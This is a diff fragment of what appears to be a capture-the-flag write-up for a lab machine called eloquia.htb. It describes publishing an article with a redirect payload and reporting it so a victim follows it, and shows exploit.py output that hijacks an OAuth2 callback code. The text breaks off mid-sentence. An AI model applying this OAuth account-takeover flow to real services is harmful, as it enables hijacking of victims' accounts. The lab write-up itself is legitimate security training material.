@@ -203,15 +203,13 @@ Ill create a python script that starts a server on my machine and ill use the `h
 
 ![](Pasted%20image%2020261230181528.png)
 
-Ill send them to my server
+Ill publish the article with this payload to redirect them to my server then immediately report it, upon reporting 
 
 ```python
 ❯❯❯ python3 exploit.py
 [+] Logged into Eloquia as ethan
 [+] Logged into Qooqle as ethan
 Running on all addresses (0.0.0.0)
- * Running on http://127.0.0.1:80
- * Running on http://192.168.86.128:80
 Press CTRL+C to quit
 [+] Redirecting victim to http://eloquia.htb/accounts/oauth2/qooqle/callback/?code=fY67wUFDA1jSd2kKSNbLCDKpzcGokj
 10.10.14.183 - - [30/Dec/2026 18:15:38] "GET /start HTTP/1.1" 302 -
@@ -219,4 +217,4 @@ Press CTRL+C to quit
 10.129.244.81 - - [30/Dec/2026 18:16:21] "GET /start HTTP/1.1" 302 -
 ```
 
-
+Then with my server already running i can 
